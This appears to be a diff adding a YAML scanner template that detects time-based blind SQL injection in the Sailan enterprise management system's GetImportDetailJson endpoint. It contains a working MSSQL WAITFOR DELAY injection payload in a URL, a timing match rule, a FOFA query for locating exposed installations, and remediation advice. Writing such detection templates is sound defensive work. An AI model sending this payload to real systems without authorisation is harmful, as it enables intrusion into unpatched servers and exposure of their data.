@@ -1,0 +1,78 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2703
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /BaseModule/ExcelImport/GetImportDetailJson?ImportId=1%27%3b0--
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 基线步骤：延时表达式替换为 0，测量响应耗时
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /BaseModule/ExcelImport/GetImportDetailJson?ImportId=1%27%3bWAITFOR+DELAY+'0:0:6'--
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 注入步骤：拼接延时载荷（仅延时探测，不取数）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    Target: body
+    Condition: gt_baseline
+    Content: ""
+    Logic: ""
+    DeltaMs: 5000
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - sqli
+  - blind-sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 赛蓝企业管理系统GetImportDetailJson存在SQL注入漏洞
+    Description: |-
+      font style="color:rgba(0, 0, 0, 0.9);"赛蓝企业管理系统 GetlmportDetaiJson 接囗处SQL注入漏洞，未经身份验证的远程攻击者除了可以利用 SQL 注入漏洞获取数据库中的信息(例如，管理员后台密码、站点的用户个人信息)之外，甚至在高权限的情况可向服务器中写入木马，进一步获取服务器系统权限。/font
+      基线时间盲注：第 1 步将延时表达式替换为 0 作基线；第 2 步注入 MSSQL WAITFOR 延时 6 秒；注入趟耗时 ≥ 基线 + 5000ms 即判定。基线同趟实测，只做延时探测不取数。
+      后端不支持该延时函数、接口需鉴权或网络抖动过大时漏报/偶发误判，命中后建议复核。
+    Solution: 使用参数化查询/预编译语句；对输入做类型与格式校验；数据库账号最小权限；升级官方修复版本。
+    AffectedProducts: ●FOFA:body="www.cailsoft.com" body="赛蓝企业管理系统"
+  en:
+    Name: Sailan SQL Injection (Time-based Blind)
+    Description: |-
+      Baseline time-based blind: step 1 replaces the delay expression with 0 as baseline; step 2 injects MSSQL WAITFOR delay of 6 s; >= baseline + 5000 ms confirms it. Delay probing only.
+      Misses when the backend lacks the delay function or the endpoint requires authentication; verify after a hit.
+    Solution: Use parameterized queries/prepared statements; validate input types; least-privilege DB accounts; upgrade to the official fixed version.
+    AffectedProducts: Sailan
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://www.yuque.com/mstir/xinyue-wiki/86c8a1081a198cf1a060fe32a2d181f7
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
